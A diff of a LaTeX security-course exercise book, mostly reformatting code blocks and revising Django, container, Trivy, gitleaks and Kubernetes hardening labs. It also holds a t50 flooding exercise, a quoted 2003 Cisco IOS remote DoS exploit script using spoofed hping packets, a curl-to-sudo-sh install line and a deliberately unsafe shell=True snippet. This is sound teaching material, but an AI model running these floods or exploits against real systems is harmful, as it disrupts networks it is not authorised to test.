@@ -2461,7 +2461,7 @@ Apart from TCP,UDP and ICMP this tool can also produce packets for dynamic routi
     5. Be nice when using t50, the author DENIES its use for DoS/DDoS purposes.
     6. Running t50 with '--protocol T50' option sends ALL protocols sequentially.
 
-\end{alltt}
+\end{minted}
 
 
 {\bf Suggested method:}\\
@@ -2470,9 +2470,9 @@ Connect to the LAB network using Ethernet! Borrow a USB network card if you dont
 Start your Kali VM in bridged mode, try a basic TCP flooding attack against the server provided by the instructor, or your own Debian server.
 
 Run the help page, and browse options.
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 t50 -h
-\end{alltt}
+\end{minted}
 
 
 
@@ -2534,11 +2534,11 @@ Follow the URLs above, or more updated versions.
 {\bf Solution:}\\
 When you have looked up and seen the names of a few relevant functions like these below, you are done:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{python}
 django.utils.html escape(text)
 django.utils.safestring
 django.utils.dateparse
-\end{alltt}
+\end{minted}
 
 Note the links after where you can see the source implementation, for example:\\
 \url{https://docs.djangoproject.com/en/2.2/_modules/django/utils/html/#escape}
@@ -2652,13 +2652,13 @@ Try the library Scapy locally your workstation with Linux
 Running Scapy will allow you to produce network packets according to some pattern.
 
 On Debian 12 it can be installed easily, on Kali it is probably already there:
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 sudo apt install python3-scapy
 git clone https://codeberg.org/kramse/frankenpacket.git
 cd frankenpacket/hlk-mpls-vxlan-datacenter/
 
 python3 mpls-vxlan-datacenter.py
-\end{alltt}
+\end{minted}
 
 
 {\bf Suggested method:}\\
@@ -2742,7 +2742,7 @@ Note: using hping and not hping3, so syntax might not work directly, but for ins
 
 
 
-\begin{alltt}\scriptsize
+\begin{minted}[fontsize=\scriptsize]{shell}
 #!/bin/tcsh -f
 #
 # Remote DoS exploit against the recent Cisco IOS vuln. Cisco doc. 44020
@@ -2793,11 +2793,10 @@ foreach protocol (53 55 77 103)
 end
 
 # milw0rm.com [2003-07-22]
-\end{alltt}
+\end{minted}
 
 another version:
-\begin{alltt}\scriptsize
-\small
+\begin{minted}[fontsize=\scriptsize]{shell}
 #!/bin/tcsh -f
 # 2003-07-21 pdonahue
 # cisco-44020.sh
@@ -2818,7 +2817,7 @@ foreach protocol (53 55 77 103)
 /usr/local/sbin/hping $1 --rawip --rand-source --ttl $2 --ipproto
 $protocol --count 19 --interval u250 --data 26
 end
-\end{alltt}
+\end{minted}
 
 % https://www.webhostingtalk.nl/bugtraq-mailing-lijst/27014-re-cisco-ios-exploit-44020-a.html#post69784
 % RE: Cisco IOS exploit (44020)
@@ -3159,15 +3158,15 @@ Work in your team. We use a Python container for development, so the Python vers
 
 Start a Python container with your project folder mounted into it:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 mkdir -p ~/django-polls
 cd ~/django-polls
 nerdctl run -it --name polls -p 8000:8000 -v "$PWD":/app -w /app python:3.13 bash
-\end{alltt}
+\end{minted}
 
 Inside the container, follow the tutorial:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 python --version
 pip install django
 python -m django --version
@@ -3175,9 +3174,11 @@ mkdir djangotutorial
 django-admin startproject mysite djangotutorial
 cd djangotutorial
 python manage.py runserver 0.0.0.0:8000
-\end{alltt}
+\end{minted}
 
-Open \verb+http://localhost:8000+ in your browser. You should see the Django welcome page.
+Open \verb+http://localhost:8000+ in your browser. You should see the Django welcome page, similar to the screenshot.
+
+\hlkimage{10cm}{django-app-1.png}
 
 Then continue with the tutorial, part 1 and as much of part 2 as you can:\\
 \link{https://docs.djangoproject.com/en/6.1/intro/tutorial01/}\\
@@ -3192,24 +3193,25 @@ The tutorial says \verb+python manage.py runserver+, but inside a container you 
 
 When you leave the container, get back in with Django still installed:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 nerdctl start -ai polls
-\end{alltt}
+\end{minted}
 
-On Linux the container runs as root, so new files are owned by root. If you cannot edit them on the laptop, fix ownership:
+On Linux the container might run as root, so new files are possibly owned by root. If you cannot edit them on the laptop, fix ownership:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 sudo chown -R $USER: ~/django-polls
-\end{alltt}
+\end{minted}
 
 {\bf Solution:}\\
-When the polls app answers at \verb+http://localhost:8000/polls/+ you are done. If you also have the admin site at \verb+/admin/+ with a superuser, even better.
+When the polls app answers at \verb+http://localhost:8000/+ you are done. If you also have the admin site at \verb+/admin/+ with a superuser, cool!
 
 {\bf Discussion:}\\
 Open \verb+mysite/settings.py+. Find \verb+SECRET_KEY+, \verb+DEBUG+ and \verb+ALLOWED_HOSTS+. Which of these would be a problem if this was deployed as-is?
 
-What does \verb+python manage.py check --deploy+ report?
+What does this command give you \verb+python manage.py check --deploy+?
 
+Any issues you would like to fix in production?
 
 \chapter{\faExclamationTriangle\ Container image with non-root user and Trivy scan - 45min}
 \label{ex:django-nonroot-trivy}
@@ -3221,16 +3223,16 @@ Build a container image for the polls app that runs with gunicorn as a non-root 
 The development server is not meant for production, and containers running as root make a compromise worse. Scanning the image shows which vulnerabilities we ship.
 
 {\bf Suggested method:}\\
-In the \verb+djangotutorial+ folder create \verb+requirements.txt+:
+In the \verb+djangotutorial+ folder create \verb+requirements.txt+ with this content:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{text}
 Django
 gunicorn
-\end{alltt}
+\end{minted}
 
 Create a \verb+Dockerfile+:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 FROM python:3.13-slim
 
 ENV PYTHONDONTWRITEBYTECODE=1 PYTHONUNBUFFERED=1
@@ -3244,37 +3246,89 @@ RUN useradd --uid 10001 --no-create-home app && chown -R app /app
 USER 10001
 
 EXPOSE 8000
-CMD ["gunicorn", "mysite.wsgi:application", "--bind", "0.0.0.0:8000"]
-\end{alltt}
+CMD ["gunicorn", "--no-control-socket", "--bind", "0.0.0.0:8000", "mysite.wsgi"]
+\end{minted}
 
 Build the image into the \verb+k8s.io+ namespace, so Kubernetes can use it later without a registry:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 nerdctl --namespace k8s.io build -t polls:0.1 .
 nerdctl --namespace k8s.io images
-\end{alltt}
+\end{minted}
 
-Check it runs as non-root, then start it on another port:
+Check it runs as non-root. A command given after the image name replaces
+the image's default command (\verb+CMD+), so the container runs \verb+id+
+instead of gunicorn, prints the user it runs as, and exits:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 nerdctl --namespace k8s.io run --rm polls:0.1 id
-nerdctl --namespace k8s.io run --rm -p 8001:8000 polls:0.1
-\end{alltt}
+\end{minted}
 
-Open \verb+http://localhost:8001/polls/+
+Expected output similar to:
+\begin{minted}[fontsize=\footnotesize]{shell}
+hlk@alice:~/django-polls/djangotutorial$ nerdctl --namespace k8s.io run --rm polls:0.1 id
+uid=10001(app) gid=10001(app) groups=10001(app)
+\end{minted}
+
+Aka -- not \verb+uid=0(root)+.
+
+Then start it on another port:
+
+\begin{minted}[fontsize=\footnotesize]{shell}
+nerdctl --namespace k8s.io run --rm -p 8001:8000 polls:0.1
+\end{minted}
+
+
+
+
+
+Expected output similar to this:
+\begin{minted}[fontsize=\footnotesize]{shell}
+hlk@alice:~/django-polls/djangotutorial$ nerdctl --namespace k8s.io run --rm -p 8001:8000 polls:0.1
+[2026-12-08 18:28:05 +0000] [1] [INFO] Starting gunicorn 27.0.1
+[2026-12-08 18:28:05 +0000] [1] [INFO] Listening at: http://0.0.0.0:8000 (1)
+[2026-12-08 18:28:05 +0000] [1] [INFO] Using worker: sync
+[2026-12-08 18:28:05 +0000] [7] [INFO] Booting worker with pid: 7
+\end{minted}
+
+Open \verb+http://localhost:8001/+ or \verb+http://localhost:8001/polls/+
 
 Save the image to a file and scan it with Trivy:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 nerdctl --namespace k8s.io save -o polls.tar polls:0.1
-trivy image --input polls.tar
 trivy image --input polls.tar --severity HIGH,CRITICAL
-\end{alltt}
+\end{minted}
+
+\begin{minted}[fontsize=\footnotesize]{shell}
+hlk@alice:~/django-polls/djangotutorial$ trivy image --input polls.tar --severity HIGH,CRITICAL
+2026-12-08T19:41:01+01:00	INFO	[vuln] Vulnerability scanning is enabled
+2026-12-08T19:41:01+01:00	INFO	[secret] Secret scanning is enabled
+2026-12-08T19:41:01+01:00	INFO	[secret] If your scanning is slow, please try
+'--scanners vuln' to disable secret scanning
+2026-12-08T19:41:01+01:00	INFO	[secret] Please see https://trivy.dev/docs/v0.77/guide/
+scanner/secret#recommendation for faster secret detection
+2026-12-08T19:41:01+01:00	INFO	Detected OS	family="debian" version="13.8"
+2026-12-08T19:41:01+01:00	INFO	[debian] Detecting vulnerabilities... os_version="13" pkg_num=87
+\end{minted}
+
+If you want to see ALL vulns, use `trivy image --input polls.tar`
 
 {\bf Hints:}\\
 The admin site looks unstyled with gunicorn, because gunicorn does not serve static files. That is fine for this exercise.
 
 If \verb+nerdctl build+ fails, check that BuildKit is running in Rancher Desktop.
+
+If Trivy is not installed check the exercise \ref{ex:sw-trivy-k3s} and the install instructions from\\
+\url{https://trivy.dev/docs/latest/getting-started/installation/}
+
+Currently they are:
+\begin{minted}[fontsize=\footnotesize]{shell}
+curl -sfL https://raw.githubusercontent.com/aquasecurity/trivy/main/contrib/install.sh | sudo sh -s -- -b /usr/local/bin v0.77.0
+aquasecurity/trivy info checking GitHub for tag 'v0.77.0'
+aquasecurity/trivy info found version: 0.77.0 for v0.77.0/Linux/64bit
+aquasecurity/trivy info installed /usr/local/bin/trivy
+\end{minted}
 
 {\bf Solution:}\\
 When \verb+id+ shows \verb+uid=10001+ and the app answers on port 8001, you are done.
@@ -3299,64 +3353,88 @@ Secrets committed to Git stay in the history, even after they are removed from t
 {\bf Suggested method:}\\
 Start Forgejo in its own namespace:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 kubectl create namespace git
 kubectl -n git create deployment forgejo --image=codeberg.org/forgejo/forgejo:16 --port=3000
 kubectl -n git get pods --watch
-kubectl -n git port-forward deployment/forgejo 3000:3000
-\end{alltt}
+\end{minted}
 
-Open \verb+http://localhost:3000+, choose SQLite3 as database in the installer, and create an administrator account. Create an empty repository named \verb+polls+.
+Wait for it to become `Running`, then press ctrl-c or in another window start the port forward:
+
+\begin{minted}[fontsize=\footnotesize]{shell}
+kubectl -n git port-forward deployment/forgejo 3000:3000
+\end{minted}
+
+Open \verb+http://localhost:3000+,
+
+Make sure to check the following:
+\begin{list2}
+\item Choose SQLite3 as database in the installer
+\item Expand `Administrator account settings`, and create an administrator account.
+\end{list2}
+
+
+Create an empty repository named \verb+polls+ -- plus sign menu at the upper rightmost corner.
+
+
 
 Push the app from the \verb+djangotutorial+ folder:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 git init
 git add .
 git commit -m "Polls app"
 git branch -M main
 git remote add origin http://localhost:3000/YOURUSER/polls.git
 git push -u origin main
-\end{alltt}
+\end{minted}
+
+\eject
+If all goes well you will have it in the Git repo:
+\hlkimage{10cm}{forgejo-1.png}
 
 Install gitleaks and scan the repository:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 sudo apt install gitleaks
 gitleaks detect --source . -v
-\end{alltt}
+\end{minted}
 
-Tasks:
+
+Next tasks would be to make gitleaks actually detect bad stuff!:
 \begin{list2}
-\item 10min Did gitleaks find the \verb+SECRET_KEY+ in \verb+mysite/settings.py+? If not, add the custom rule from the hints and scan again
-\item 10min Remove the key from \verb+settings.py+, commit, and scan again. Is it still found?
-\item 10min Add a pre-commit hook, then try to commit a fake key such as \verb+API_KEY = "sk-test-1234567890abcdef1234567890abcdef"+
+\item Did gitleaks find the \verb+SECRET_KEY+ in \verb+mysite/settings.py+? If not, add the custom rule from the hints and scan again
+\item Add a pre-commit hook, then try to commit a fake key such as\\
+ \verb+API_KEY = "sk-test-1234567890abcdef1234567890abcdef"+
 \end{list2}
 
 {\bf Hints:}\\
-A custom rule in \verb+.gitleaks.toml+, used with \verb+gitleaks detect --source . -v --config .gitleaks.toml+:
+A custom rule in \verb+.gitleaks.toml+, :
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 [extend]
 useDefault = true
 
 [[rules]]
 id = "django-secret-key"
 description = "Django SECRET_KEY"
-regex = '''SECRET_KEY\textbackslash{}s*=\textbackslash{}s*['"]django-insecure-[^'"]+['"]'''
-\end{alltt}
+regex = '''SECRET_KEY\s*=\s*['"]django-insecure-[^'"]+['"]'''
+\end{minted}
+
+To be used with \verb+gitleaks detect --source . -v --config .gitleaks.toml+
+
 
 A pre-commit hook in \verb+.git/hooks/pre-commit+, remember \verb+chmod +x+ on it:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 #!/bin/sh
 gitleaks protect --staged -v
-\end{alltt}
+\end{minted}
 
-The Forgejo data is lost if the pod restarts. That is fine for this exercise.
+Note: The Forgejo data is lost if the pod restarts. That is fine for this exercise.
 
 {\bf Solution:}\\
-When gitleaks finds the key in the history, and the hook blocks the fake key, you are done.
+When gitleaks finds the key, you are done.
 
 {\bf Discussion:}\\
 The key is removed from the code but still in the history. What must be done now: rotate the key, rewrite the history, or both?
@@ -3376,10 +3454,11 @@ CI/CD pipelines run the same checks on every change, so security does not depend
 {\bf Suggested method:}\\
 Install the Tekton CLI \verb+tkn+:
 \begin{list2}
-\item Debian: download the \verb+.deb+ from the releases page and install with \verb+sudo apt install ./tektoncd-cli-VERSION_Linux-64bit.deb+\\
-\link{https://github.com/tektoncd/cli/releases}
+\item Debian: download the \verb+.deb+ from the releases page:\\
+\link{https://github.com/tektoncd/cli/releases}\\
+and install with \verb+sudo apt install ./tektoncd-cli-*_Linux-64bit.deb+\\
 \item Mac: \verb+brew install tektoncd-cli+
-\item Windows: \verb+choco install tektoncd-cli --confirm+ or \verb+scoop install tektoncd-cli+
+\item Windows: Try using your favourite \verb+choco install tektoncd-cli --confirm+ or \verb+scoop install tektoncd-cli+
 \end{list2}
 
 Follow the tutorials, in this order:\\
@@ -3390,27 +3469,28 @@ The tutorials create a cluster with minikube. Skip that step, and use your exist
 
 Watch the pods being created while a task runs:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 kubectl get pods --watch
-\end{alltt}
+\end{minted}
 
 {\bf Hints:}\\
 If \verb+tkn+ gives trouble, \verb+kubectl+ shows the same:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 kubectl get taskruns
 kubectl get pipelineruns
 kubectl logs POD-NAME --all-containers
-\end{alltt}
+\end{minted}
 
 Do not clean up after the Tasks tutorial, the Pipelines tutorial continues from it.
 
 {\bf Solution:}\\
 When the pipeline from the Pipelines tutorial has run successfully, you are done.
 
-After researching this, we could add our own project: a pipeline that clones the polls app, runs gitleaks and Bandit, builds the image and scans it with Trivy.
 
 {\bf Discussion:}\\
+After researching this, we could add our own project: a pipeline that clones the polls app, runs gitleaks and Bandit, builds the image and scans it with Trivy.
+
 Which steps would you put in a pipeline for the polls app, and in which order?
 
 Should the pipeline stop the build on a HIGH finding from Trivy, or only report it?
@@ -3431,22 +3511,23 @@ A pipeline is just a list of commands that must all succeed. Running them as a s
 {\bf Suggested method:}\\
 Install the tools:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 sudo apt install gitleaks bandit
 trivy --version
-\end{alltt}
+\end{minted}
 
 In the \verb+djangotutorial+ folder create \verb+ci.sh+:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 #!/bin/sh
 set -e
 
 echo "=== Secrets scan ==="
 gitleaks detect --source . -v
 
-echo "=== Static analysis ==="
-bandit -r . -x ./.venv
+# If installed, or we could add it
+# echo "=== Static analysis ==="
+# bandit -r . -x ./.venv
 
 echo "=== Build image ==="
 nerdctl --namespace k8s.io build -t polls:ci .
@@ -3456,20 +3537,20 @@ nerdctl --namespace k8s.io save -o polls-ci.tar polls:ci
 trivy image --input polls-ci.tar --severity HIGH,CRITICAL --exit-code 1
 
 echo "=== All checks passed ==="
-\end{alltt}
+\end{minted}
 
 Run it:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 chmod +x ci.sh
 ./ci.sh
-\end{alltt}
+\end{minted}
 
 Tasks:
 \begin{list2}
-\item 10min Run the script. Which step fails first?
-\item 15min Fix or accept the findings until the script passes
-\item 10min Break it on purpose: add \verb+import subprocess+ and \verb+subprocess.call(cmd, shell=True)+ to a view. Does Bandit stop the script?
+\item Run the script. Which step fails first?
+\item Fix or accept the findings until the script passes
+\item Break it on purpose?: add bad things like \verb+import subprocess+ and \verb+subprocess.call(cmd, shell=True)+ to a view.
 \end{list2}
 
 {\bf Hints:}\\
@@ -3500,9 +3581,10 @@ Kubernetes runs containers with few restrictions by default. A security context 
 {\bf Suggested method:}\\
 This uses the image \verb+polls:0.1+ built into the \verb+k8s.io+ namespace with \verb+nerdctl+.
 
-Create a folder \verb+k8s+ and the file \verb+k8s/polls.yaml+:
+\eject
+Create a folder \verb+k8s+ and the file \verb+k8s/polls.yaml+ -- file is in the kramse-labs repo!:
 
-\begin{alltt}
+\begin{minted}[fontsize=\scriptsize]{yaml}
 apiVersion: apps/v1
 kind: Deployment
 metadata:
@@ -3546,7 +3628,7 @@ spec:
           mountPath: /tmp
       volumes:
       - name: tmp
-        emptyDir: \{\}
+        emptyDir: {}
 ---
 apiVersion: v1
 kind: Service
@@ -3559,30 +3641,37 @@ spec:
   ports:
   - port: 8000
     targetPort: 8000
-\end{alltt}
+\end{minted}
 
 Deploy and test:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 kubectl create namespace polls
-kubectl apply -f k8s/polls.yaml
+kubectl apply -f polls.yaml
 kubectl -n polls get pods --watch
+\end{minted}
+
+Wait for it to become `Running`, then press ctrl-c or in another window start the port forward:
+
+\begin{minted}[fontsize=\footnotesize]{shell}
 kubectl -n polls port-forward service/polls 8000:8000
-\end{alltt}
+\end{minted}
+
+
+
 
 Open \verb+http://localhost:8000/polls/+
 
 Scan the manifests:
 
-\begin{alltt}
-trivy config k8s/
-\end{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
+trivy config polls.yaml
+\end{minted}
 
 Tasks:
 \begin{list2}
-\item 15min Deploy and get the app answering
-\item 10min Try to vote in a poll, or log in to the admin site. What fails, and why?
-\item 10min Run \verb+trivy config k8s/+. Remove one line from the \verb+securityContext+ and scan again. What does Trivy report?
+\item Deploy and get the app answering
+\item Run \verb+trivy config polls.yaml+. Remove one line from the \verb+securityContext+ and scan again. What does Trivy report?
 \end{list2}
 
 {\bf Hints:}\\
@@ -3593,9 +3682,11 @@ gunicorn needs a writable \verb+/tmp+, which is why there is an \verb+emptyDir+ 
 SQLite writes to \verb+db.sqlite3+ in \verb+/app+, which is now read-only.
 
 {\bf Solution:}\\
-When the app answers through the port-forward, and you can explain why writes fail, you are done.
+When the app answers through the port-forward, and you can run trivy a few times, you are done.
 
 {\bf Discussion:}\\
+The next steps would be to get the app working with these constraints.
+
 How would you make the database writable without removing \verb+readOnlyRootFilesystem+?
 
 Which line in the \verb+securityContext+ do you think protects the most, and why?
@@ -3613,42 +3704,42 @@ Secrets do not belong in source code or images. Network policies limit who can t
 {\bf Suggested method:}\\
 In \verb+mysite/settings.py+ read the key and debug flag from the environment, and allow the service name as host:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{python}
 import os
 
 SECRET_KEY = os.environ["DJANGO_SECRET_KEY"]
 DEBUG = os.environ.get("DJANGO_DEBUG", "False") == "True"
 ALLOWED_HOSTS = ["localhost", "127.0.0.1", "polls", "polls.polls.svc"]
-\end{alltt}
+\end{minted}
 
 Rebuild the image as \verb+polls:0.2+, and generate a new key:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 nerdctl --namespace k8s.io build -t polls:0.2 .
 python3 -c 'import secrets; print(secrets.token_urlsafe(50))'
-\end{alltt}
+\end{minted}
 
 Create the Secret and look at it:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 kubectl -n polls create secret generic polls --from-literal=DJANGO_SECRET_KEY=PASTE-KEY-HERE
 kubectl -n polls get secret polls -o yaml
 kubectl -n polls get secret polls -o jsonpath='\{.data.DJANGO_SECRET_KEY\}' | base64 -d
-\end{alltt}
+\end{minted}
 
 In \verb+k8s/polls.yaml+ change the image to \verb+polls:0.2+ and add to the container:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{yaml}
         envFrom:
         - secretRef:
             name: polls
-\end{alltt}
+\end{minted}
 
 Apply, and check the app still answers through the port-forward.
 
-Now add \verb+k8s/netpol.yaml+, which denies all traffic in the namespace:
+Advanced: Now add \verb+k8s/netpol.yaml+, which denies all traffic in the namespace:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{yaml}
 apiVersion: networking.k8s.io/v1
 kind: NetworkPolicy
 metadata:
@@ -3659,20 +3750,20 @@ spec:
   policyTypes:
   - Ingress
   - Egress
-\end{alltt}
+\end{minted}
 
 Test from another pod before and after applying it:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 kubectl apply -f k8s/netpol.yaml
 kubectl -n polls run test --rm -it --image=busybox --restart=Never -- wget -qO- -T 3 http://polls:8000/polls/
-\end{alltt}
+\end{minted}
 
 Tasks:
 \begin{list2}
-\item 15min Move the key into a Secret, rebuild and deploy
-\item 10min Apply the default deny policy. Is the test pod blocked? Does the port-forward still work?
-\item 10min Write a second policy that allows ingress on port 8000, only from pods with the label \verb+access: polls+, and test it with \verb+kubectl run --labels=access=polls+
+\item Move the key into a Secret, rebuild and deploy
+\item Apply the default deny policy. Is the test pod blocked? Does the port-forward still work?
+\item Write a second policy that allows ingress on port 8000, only from pods with the label \verb+access: polls+, and test it with \verb+kubectl run --labels=access=polls+
 \end{list2}
 
 {\bf Hints:}\\
@@ -3703,16 +3794,28 @@ Hardened manifests only help if everyone uses them. An admission policy makes Ku
 {\bf Suggested method:}\\
 Install Kyverno with Helm:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 helm repo add kyverno https://kyverno.github.io/kyverno/
 helm repo update
 helm install kyverno kyverno/kyverno -n kyverno --create-namespace
 kubectl -n kyverno get pods --watch
-\end{alltt}
+\end{minted}
+Wait for it to become `Running`, then press ctrl-c
 
-Create \verb+k8s/policy-nonroot.yaml+:
+Output should be similar to:
+\begin{minted}[fontsize=\footnotesize]{shell}
+hlk@alice:~/projects/kramse-labs/kubernetes$ kubectl -n kyverno get pods
+NAME                                             READY   STATUS    RESTARTS   AGE
+kyverno-admission-controller-777f447497-rckpf    1/1     Running   0          47s
+kyverno-background-controller-76b58f7bbf-2zjmg   1/1     Running   0          47s
+kyverno-cleanup-controller-65497c54ff-jkgzk      1/1     Running   0          47s
+kyverno-reports-controller-5959766b88-gtgsj      1/1     Running   0          47s
+\end{minted}
 
-\begin{alltt}
+
+Create \verb+policy-nonroot.yaml+ -- also available in kramse-labs repo:
+
+\begin{minted}[fontsize=\footnotesize]{yaml}
 apiVersion: kyverno.io/v1
 kind: ClusterPolicy
 metadata:
@@ -3735,23 +3838,25 @@ spec:
         spec:
           securityContext:
             runAsNonRoot: true
-\end{alltt}
+\end{minted}
 
 Apply it and test:
 
-\begin{alltt}
-kubectl apply -f k8s/policy-nonroot.yaml
+\begin{minted}[fontsize=\footnotesize]{shell}
+kubectl apply -f policy-nonroot.yaml
 kubectl get clusterpolicy
 kubectl -n polls run bad --image=nginx --restart=Never
-kubectl apply -f k8s/polls.yaml
-\end{alltt}
+kubectl apply -f polls.yaml
+\end{minted}
 
 Tasks:
 \begin{list2}
-\item 15min Install Kyverno and apply the policy. Is \verb+nginx+ rejected? Is the polls Deployment accepted?
-\item 10min Remove \verb+runAsNonRoot: true+ from \verb+k8s/polls.yaml+ and apply. What happens?
-\item 15min Add a second rule that requires \verb+allowPrivilegeEscalation: false+ on all containers, and test it
+\item Install Kyverno and apply the policy. Is \verb+nginx+ rejected? Is the polls Deployment accepted?
+\item Remove \verb+runAsNonRoot: true+ from \verb+k8s/polls.yaml+ and apply. What happens?
+\item Add a second rule that requires \verb+allowPrivilegeEscalation: false+ on all containers, and test it
 \end{list2}
+
+Note: this exercise can break in many ways, so experiment and try to understand the main parts.
 
 {\bf Hints:}\\
 Kyverno also creates matching rules for Deployments, so a bad Deployment is rejected directly, not only its pods.
@@ -3762,7 +3867,7 @@ The Kyverno policy library has ready-made policies, for example \emph{Disallow P
 For a container-level field, the pattern goes under \verb+spec.containers+ with a \verb+securityContext+ for each container.
 
 {\bf Solution:}\\
-When \verb+nginx+ is rejected with your message and the polls Deployment is accepted, you are done.
+Best case is when \verb+nginx+ is rejected with your message and the polls Deployment is accepted.
 
 {\bf Discussion:}\\
 \verb+failureAction: Audit+ only reports violations. When would you start with Audit instead of Enforce?
@@ -3784,10 +3889,10 @@ Try the program XX locally your workstation
 Running XXX will allow you to analyse
 
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 
 
-\end{alltt}
+\end{minted}
 
 
 {\bf Suggested method:}\\
